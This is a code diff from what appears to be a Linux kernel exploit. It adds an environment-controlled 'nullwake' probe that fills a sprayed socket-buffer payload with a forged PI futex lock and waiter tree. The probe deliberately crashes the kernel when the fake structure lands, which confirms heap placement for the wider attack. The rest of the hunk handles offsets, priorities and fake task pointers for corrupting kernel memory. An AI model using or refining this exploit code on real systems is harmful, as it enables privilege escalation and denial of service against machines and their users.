@@ -622,6 +622,11 @@ void prepare_ctxs(void) {
 int prepare_skb_payload(uintptr_t base, int payload_mode) {
   memset(skb_buf, 0, SKB_SEND_SIZE);
 
+  int nullwake_probe = 0;
+  {
+    const char *probe = getenv("SLIDE_PROBE");
+    nullwake_probe = (probe && !strcmp(probe, "nullwake"));
+  }
   uintptr_t delta = (uintptr_t)SKB_DATA_DELTA;
   {
     /* calibration knob: sweep ±bytes to find where the skb payload
@@ -702,10 +707,19 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     unsigned char *p = skb_buf + chunk + SKB_FRAG_BIAS;
 
     put32(p, LOCK_OFF + 0x00, 0);
-    /* slide mode now ALSO populates the fake lock's waiters tree: the PI
-     * walk must find W0 there for the erase-write to fire (empty tree in
-     * slide mode left the walk with nothing to erase -> no write) */
-    if (payload_mode == PAGE_PAYLOAD_SLIDE && slide_fake_noowner()) {
+    /* SLIDE_PROBE=nullwake: landing detector. Tree populated with W0
+     * (prio 110 outranks the painted waiter's 120 so W0 stays top after
+     * the requeue) but no owner: [9] then wakes the new top's task.
+     * Landed -> wake_up_process(W0->task = NULL) = instant oops; missed
+     * -> tree reads zeros, wakes painted->task = INIT_TASK, survives. */
+    if (payload_mode == PAGE_PAYLOAD_SLIDE && nullwake_probe) {
+      put64(p, LOCK_OFF + 0x08, fake_w0);
+      put64(p, LOCK_OFF + 0x10, fake_w0);
+      put64(p, LOCK_OFF + 0x18, 0);
+      put32(p, W0_OFF + FAKE_WAITER_TREE_PRIO_OFF, 110);
+      put32(p, W0_OFF + FAKE_WAITER_PI_TREE_PRIO_OFF, 110);
+      put64(p, W0_OFF + FAKE_WAITER_TASK_OFF, 0);
+    } else if (payload_mode == PAGE_PAYLOAD_SLIDE && slide_fake_noowner()) {
       put64(p, LOCK_OFF + 0x08, 0);
       put64(p, LOCK_OFF + 0x10, 0);
       put64(p, LOCK_OFF + 0x18, 0);
